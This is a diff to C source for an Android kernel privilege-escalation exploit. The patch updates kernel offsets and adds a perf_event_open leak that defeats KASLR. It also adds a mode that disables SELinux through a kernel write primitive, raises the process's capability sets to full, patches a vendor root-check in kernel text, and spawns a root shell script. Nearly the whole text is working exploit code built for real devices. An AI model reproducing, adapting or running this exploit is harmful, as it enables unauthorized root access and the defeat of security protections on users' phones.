@@ -1,4 +1,4 @@
-﻿#define _GNU_SOURCE
+#define _GNU_SOURCE
 #include <arpa/inet.h>
 #include <errno.h>
 #include <fcntl.h>
@@ -34,12 +34,12 @@
 #define KTEXT_LINK_VA        0xffffff8008080000ULL
 #define OFF_RCU_GP_KTHREAD   0x000ead90ULL
 #define OFF_WORKER_THREAD    0x00066660ULL
-#define OFF_PID_MAX          0x0243c320ULL
-#define OFF_SELINUX_STATE    0x02f14000ULL
-#define OFF_SIG_ENFORCE      0x0244b420ULL
-#define OFF_SOCK_RMEM_FREE   0x01199d08ULL
-#define OFF_PREPARE_CREDS    0x0006eb28ULL
-#define OFF_PREPARE_CREDS_END 0x0006ec88ULL
+#define OFF_PID_MAX          0x024ac340ULL
+#define OFF_SELINUX_STATE    0x02caa000ULL
+#define OFF_SIG_ENFORCE      0x024bac60ULL
+#define OFF_SOCK_RMEM_FREE   0x010f0110ULL
+#define OFF_PREPARE_CREDS    0x0006f7f8ULL
+#define OFF_PREPARE_CREDS_END 0x0006f960ULL
 #define CAP_EFF_OFF          0x38ULL
 
 #define SKB_RB_PARENT_COLOR  0x00
@@ -53,7 +53,9 @@
 #define SKB_TRUESIZE         0xf0
 #define SKB_USERS            0xf4
 #define SKB_FCLONE_REF       0xf8
-#define SOCK_RMEM_ALLOC_OFF  0x118ULL
+#define SOCK_RMEM_ALLOC_OFF  0x108ULL
+#define OFF_OPLUS_CHECK_SITE 0x00027124ULL
+#define OPLUS_CHECK_PATCH_DELTA 0x121503f7U
 
 #define SPRAY_LEN            19776UL
 #define SPRAY_HDR            3392UL
@@ -149,17 +151,22 @@ static long read_pid_max(void) {
     if (n <= 0) return -1; b[n] = 0;
     return atol(b);
 }
-static unsigned long long read_cap_eff(void) {
+static unsigned long long read_status_cap(const char *field) {
     FILE *f = fopen("/proc/self/status", "r");
     char line[256];
     unsigned long long v = 0;
+    size_t fl = strlen(field);
     if (!f) return 0;
     while (fgets(line, sizeof(line), f)) {
-        if (!strncmp(line, "CapEff:", 7)) { v = strtoull(line + 7, NULL, 16); break; }
+        if (!strncmp(line, field, fl) && line[fl] == ':') {
+            v = strtoull(line + fl + 1, NULL, 16);
+            break;
+        }
     }
     fclose(f);
     return v;
 }
+static unsigned long long read_cap_eff(void) { return read_status_cap("CapEff"); }
 
 static void harden_park_process(const char *tag) {
     signal(SIGTERM, SIG_IGN);
@@ -194,50 +201,128 @@ static void park_forever(const char *why) {
     for (;;) pause();
 }
 
-static uint64_t leak_slide(void) {
-    wf(TR "/tracing_on", "0");
-    wf(TR "/events/sched/sched_blocked_reason/enable", "1");
-    wf(TR "/tracing_on", "1");
-    usleep(120000);
-    uint64_t votes[64]; int vc[64]; int nv = 0;
-    for (int cpu = 0; cpu < 8; cpu++) {
-        char path[128];
-        snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
-        int fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
-        if (fd < 0) continue;
-        unsigned char *buf = malloc(1 << 20);
-        for (;;) {
-            ssize_t n = read(fd, buf, 1 << 20);
-            if (n <= 0) break;
-            for (ssize_t i = 0; i + 32 <= n; i += 4) {
-                uint32_t hdr = *(uint32_t *)(buf + i);
-                uint32_t tlen = hdr & 0x1f;
-                if (tlen < 4 || tlen > 24) continue;
-                if (*(uint16_t *)(buf + i + 4) != 72) continue;
-                uint64_t caller = *(uint64_t *)(buf + i + 20);
-                if ((caller >> 40) != 0xffffffULL) continue;
-                uint64_t sl = 0; int ok = 0;
-                uint64_t s1 = (caller - (KTEXT_LINK_VA + OFF_RCU_GP_KTHREAD)) & ~0x1fffffULL;
-                if (caller - (KTEXT_LINK_VA + s1 + OFF_RCU_GP_KTHREAD) < 0x968ULL) { sl = s1; ok = 1; }
-                else {
-                    uint64_t s2 = (caller - (KTEXT_LINK_VA + OFF_WORKER_THREAD)) & ~0x1fffffULL;
-                    if (caller - (KTEXT_LINK_VA + s2 + OFF_WORKER_THREAD) < 0x4c0ULL) { sl = s2; ok = 1; }
-                }
-                if (!ok) continue;
-                int f = 0;
-                for (int k = 0; k < nv; k++) if (votes[k] == sl) { vc[k]++; f = 1; break; }
-                if (!f && nv < 64) { votes[nv] = sl; vc[nv] = 1; nv++; }
+#define PERF_LEAK_ALIGN 0x200000ULL
+#define PERF_LEAK_ROUNDS 12
+#define PERF_LEAK_MMAP_PAGES 64
+
+static uint64_t perf_sample_round(int *samples_out) {
+    struct perf_event_attr pe;
+    memset(&pe, 0, sizeof(pe));
+    pe.type = PERF_TYPE_SOFTWARE;
+    pe.config = PERF_COUNT_SW_CPU_CLOCK;
+    pe.size = sizeof(pe);
+    pe.sample_period = 1;
+    pe.sample_type = PERF_SAMPLE_IP;
+    pe.exclude_user = 1;
+    pe.exclude_hv = 1;
+    pe.disabled = 1;
+    pe.wakeup_events = 1;
+    int fd = (int)syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0);
+    if (fd < 0) {
+        pe.sample_period = 100000;
+        fd = (int)syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0);
+    }
+    *samples_out = 0;
+    if (fd < 0) return ~(uint64_t)0;
+    size_t pg = (size_t)sysconf(_SC_PAGESIZE);
+    size_t mmap_size = (size_t)(1 + PERF_LEAK_MMAP_PAGES) * pg;
+    void *mmap_buf = mmap(NULL, mmap_size, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+    if (mmap_buf == MAP_FAILED) { close(fd); return ~(uint64_t)0; }
+    struct perf_event_mmap_page *header = (struct perf_event_mmap_page *)mmap_buf;
+    ioctl(fd, PERF_EVENT_IOC_RESET, 0);
+    ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+    for (volatile long i = 0; i < 400000; i++) {
+        if ((i % 64) == 0) syscall(__NR_sched_yield);
+    }
+    ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+    uint64_t data_tail = header->data_tail;
+    uint64_t data_head = header->data_head;
+    __sync_synchronize();
+    uint64_t data_size = (uint64_t)PERF_LEAK_MMAP_PAGES * (uint64_t)pg;
+    uint8_t *base = (uint8_t *)mmap_buf + pg;
+    const uint64_t text_off = KTEXT_LINK_VA & (PERF_LEAK_ALIGN - 1);
+    const uint64_t mark_lo = text_off + 0x1000ULL;
+    const uint64_t mark_hi = text_off + 0x3000ULL;
+    uint64_t min_kip = ~(uint64_t)0;
+    int n = 0;
+    while (data_tail < data_head) {
+        struct perf_event_header *ev = (struct perf_event_header *)(base + (data_tail % data_size));
+        if (ev->size == 0) break;
+        if (data_tail + ev->size > data_head) break;
+        if (ev->type == PERF_RECORD_SAMPLE && (ev->misc & PERF_RECORD_MISC_KERNEL)) {
+            uint64_t ip = *(uint64_t *)((uint8_t *)ev + sizeof(*ev));
+            if (ip >= 0xffffff8000000000ULL) {
+                uint64_t off = ip & (PERF_LEAK_ALIGN - 1);
+                if (off >= mark_lo && off <= mark_hi && ip < min_kip) min_kip = ip;
+                n++;
             }
         }
-        free(buf); close(fd);
+        data_tail += ev->size;
     }
-    wf(TR "/events/sched/sched_blocked_reason/enable", "0");
-    wf(TR "/tracing_on", "0");
+    header->data_tail = data_tail;
+    munmap(mmap_buf, mmap_size);
+    close(fd);
+    *samples_out = n;
+    return min_kip;
+}
+
+static uint64_t leak_slide(void) {
+    uint64_t text_off = KTEXT_LINK_VA & (PERF_LEAK_ALIGN - 1);
+    struct { uint64_t slot; int hits; uint64_t min; } cand[8];
+    int nc = 0;
+    uint64_t min_any = ~(uint64_t)0;
+    int total = 0;
+    for (int round = 0; round < PERF_LEAK_ROUNDS; round++) {
+        int n = 0;
+        uint64_t m = perf_sample_round(&n);
+        total += n;
+        if (m == ~(uint64_t)0) { logmsg("[-] perf round=%d collected nothing", round); continue; }
+        if (m < min_any) min_any = m;
+        if (m < 0xffffff8000000000ULL) continue;
+        uint64_t slot_off = m & (PERF_LEAK_ALIGN - 1);
+        if (slot_off < text_off + 0x1000ULL || slot_off > text_off + 0x3000ULL) {
+            logmsg("[-] perf round=%d samples=%d min_kip=%#llx slot_off=%#llx outside window",
+                   round, n, (unsigned long long)m, (unsigned long long)slot_off);
+            continue;
+        }
+        uint64_t slot = m & ~(PERF_LEAK_ALIGN - 1);
+        int idx = -1;
+        for (int i = 0; i < nc; i++) if (cand[i].slot == slot) { idx = i; break; }
+        if (idx < 0) {
+            if (nc == 8) continue;
+            idx = nc++;
+            cand[idx].slot = slot; cand[idx].hits = 0; cand[idx].min = ~(uint64_t)0;
+        }
+        cand[idx].hits++;
+        if (m < cand[idx].min) cand[idx].min = m;
+        logmsg("[*] perf round=%d samples=%d round_min=%#llx slot=%#llx hits=%d",
+               round, n, (unsigned long long)m, (unsigned long long)slot, cand[idx].hits);
+        int best = -1;
+        for (int i = 0; i < nc; i++)
+            if (best < 0 || cand[i].hits > cand[best].hits ||
+                (cand[i].hits == cand[best].hits && cand[i].min < cand[best].min)) best = i;
+        if (best >= 0 && cand[best].hits >= 2) break;
+    }
+    if (total == 0 || nc == 0) { logmsg("[-] perf slide leak failed total=%d", total); return 0; }
     int best = -1;
-    for (int k = 0; k < nv; k++) if (best < 0 || vc[k] > vc[best]) best = k;
-    if (best < 0 || vc[best] < 3) { logmsg("[-] slide leak failed"); return 0; }
-    logmsg("[+] slide=%#llx votes=%d", (unsigned long long)votes[best], vc[best]);
-    return votes[best];
+    for (int i = 0; i < nc; i++)
+        if (best < 0 || cand[i].hits > cand[best].hits ||
+            (cand[i].hits == cand[best].hits && cand[i].min < cand[best].min)) best = i;
+    if (best < 0 || cand[best].hits < 2) { logmsg("[-] perf slide no slot confirmed twice"); return 0; }
+    uint64_t text_base = cand[best].slot + text_off;
+    if (text_base < 0xffffff8000000000ULL || text_base >= 0xffffffc000000000ULL ||
+        (text_base & (PERF_LEAK_ALIGN - 1)) != text_off) {
+        logmsg("[-] perf slide range check failed text_base=%#llx", (unsigned long long)text_base);
+        return 0;
+    }
+    uint64_t slide = text_base - KTEXT_LINK_VA;
+    if (slide >= 0x3000000000ULL || (slide & (PERF_LEAK_ALIGN - 1)) != 0) {
+        logmsg("[-] perf slide alignment check failed slide=%#llx", (unsigned long long)slide);
+        return 0;
+    }
+    logmsg("[+] perf slide=%#llx text=%#llx hits=%d", (unsigned long long)slide,
+           (unsigned long long)text_base, cand[best].hits);
+    return slide;
 }
 
 static int build_filter(struct sock_filter *p, int n_units) {
@@ -875,6 +960,16 @@ static int check_cap_eff_high(void) {
     unsigned long long c = read_cap_eff();
     return ((c >> 32) & 0xffffffffULL) != 0;
 }
+static int check_cap_eff_full(void) {
+    return (read_status_cap("CapEff") & 0xffffffffULL) == 0xffffffffULL;
+}
+static int check_cap_prm_full(void) {
+    return (read_status_cap("CapPrm") & 0xffffffffULL) == 0xffffffffULL;
+}
+static int check_cap_bnd_full(void) {
+    return (read_status_cap("CapBnd") & 0xffffffffULL) == 0xffffffffULL;
+}
+static int check_never(void) { return 0; }
 
 /* Cred leak via per-task perf_event_open on kmem_cache_alloc */
 static long parse_format_offset(const char *text, const char *field_name) {
@@ -1487,6 +1582,109 @@ int main(int argc, char **argv) {
         usleep(400000);
         ksu_handoff();
         return 0;
+    }
+
+    if (!strcmp(mode, "cph")) {
+        write_marker("cph_started", "1\n");
+        int ok_perm = 0;
+        for (int r = 0; r < 4 && !ok_perm; r++) {
+            if (check_selinux_perm()) { ok_perm = 1; break; }
+            logmsg("[cph] selinux round %d", r);
+            run_until_one_rootgate(g_ktext + OFF_SELINUX_STATE, 0x100, check_selinux_perm,
+                                   "selinux_perm", max_att, prog);
+            ok_perm = check_selinux_perm();
+            sync(); sync(); drain_spray_sockets();
+        }
+        logmsg("[cph] selinux ok=%d", ok_perm);
+        write_marker("cph_perm", ok_perm ? "ok\n" : "fail\n");
+        if (!ok_perm) park_forever("cph selinux failed");
+
+        uint64_t cred = leak_self_cred();
+        logmsg("[cph] self cred=%#llx", (unsigned long long)cred);
+        if (!cred || (cred >> 48) != 0xffffULL) {
+            write_marker("cph_cred", "fail\n");
+            park_forever("cph cred leak failed");
+        }
+        write_marker("cph_cred", "ok\n");
+
+        /* cap_effective low -> 0xffffffff */
+        for (int r = 0; r < 4 && !check_cap_eff_full(); r++) {
+            uint32_t oldv = (uint32_t)read_status_cap("CapEff");
+            uint32_t amt = oldv + 1U;
+            logmsg("[cph] cap_eff round %d old=%#x amt=%#x", r, oldv, amt);
+            run_until_one_rootgate(cred + 0x38, amt, check_cap_eff_full, "cap_eff", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        /* cap_permitted low -> 0xffffffff */
+        for (int r = 0; r < 4 && !check_cap_prm_full(); r++) {
+            uint32_t oldv = (uint32_t)read_status_cap("CapPrm");
+            uint32_t amt = oldv + 1U;
+            logmsg("[cph] cap_prm round %d old=%#x amt=%#x", r, oldv, amt);
+            run_until_one_rootgate(cred + 0x30, amt, check_cap_prm_full, "cap_prm", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        /* cap_bset low -> 0xffffffff */
+        for (int r = 0; r < 4 && !check_cap_bnd_full(); r++) {
+            uint32_t oldv = (uint32_t)read_status_cap("CapBnd");
+            uint32_t amt = oldv + 1U;
+            logmsg("[cph] cap_bnd round %d old=%#x amt=%#x", r, oldv, amt);
+            run_until_one_rootgate(cred + 0x40, amt, check_cap_bnd_full, "cap_bnd", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        logmsg("[cph] caps now Eff=%#llx Prm=%#llx Bnd=%#llx", read_status_cap("CapEff"),
+               read_status_cap("CapPrm"), read_status_cap("CapBnd"));
+        write_marker("cph_caps", "done\n");
+        if (!check_cap_eff_full() || !check_cap_prm_full() || !check_cap_bnd_full())
+            park_forever("cph caps incomplete");
+
+        /* Patch oplus syscall root-check site (b epilogue) then verify by child setuid. */
+        int root_ok = 0;
+        for (int attempt = 0; attempt < 4 && !root_ok; attempt++) {
+            logmsg("[cph] oplus bypass write attempt %d", attempt);
+            run_until_one_rootgate(g_ktext + OFF_OPLUS_CHECK_SITE, OPLUS_CHECK_PATCH_DELTA,
+                                   check_never, "oplus_bypass", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+            unlink("/data/local/tmp/cph_root_proof");
+            unlink("/data/local/tmp/root_action.log");
+            pid_t pid = fork();
+            if (pid == 0) {
+                setsid();
+                signal(SIGHUP, SIG_IGN); signal(SIGINT, SIG_IGN); signal(SIGTERM, SIG_IGN);
+                if (setresgid(0, 0, 0) != 0) _exit(21);
+                if (setresuid(0, 0, 0) != 0) _exit(22);
+                if (getuid() != 0 || geteuid() != 0) _exit(23);
+                int pf = open("/data/local/tmp/cph_root_proof", O_WRONLY | O_CREAT | O_TRUNC, 0666);
+                if (pf >= 0) {
+                    char pb[128];
+                    int pl = snprintf(pb, sizeof(pb), "uid=%d euid=%d gid=%d egid=%d\n",
+                                      getuid(), geteuid(), getgid(), getegid());
+                    ssize_t wr = write(pf, pb, (size_t)pl); (void)wr; close(pf);
+                }
+                int lf = open("/data/local/tmp/root_action.log", O_WRONLY | O_CREAT | O_APPEND, 0666);
+                if (lf >= 0) {
+                    dup2(lf, 0); dup2(lf, 1); dup2(lf, 2);
+                    if (lf > 2) close(lf);
+                }
+                execl("/system/bin/sh", "sh", "/data/local/tmp/root_run.sh", NULL);
+                _exit(24);
+            }
+            int waited = 0, dead = 0, st = 0;
+            for (int w = 0; w < 60; w++) {
+                usleep(50000);
+                if (access("/data/local/tmp/cph_root_proof", F_OK) == 0) { root_ok = 1; break; }
+                if (!dead) {
+                    pid_t wr = waitpid(pid, &st, WNOHANG);
+                    if (wr == pid) { dead = 1; waited = 1; }
+                }
+                if (dead && w > 10) break;
+            }
+            if (root_ok) logmsg("[cph] ROOT PROOF OK pid=%d", (int)pid);
+            else logmsg("[cph] root child failed dead=%d st=%#x -> retry bypass patch", dead, st);
+        }
+        write_marker("cph_root", root_ok ? "ok\n" : "fail\n");
+        if (!root_ok) park_forever("cph root child failed");
+        logmsg("[cph] root helper running; parking parent with fds open");
+        park_forever("cph root helper running");
     }
 
     logmsg("unknown mode %s", mode);
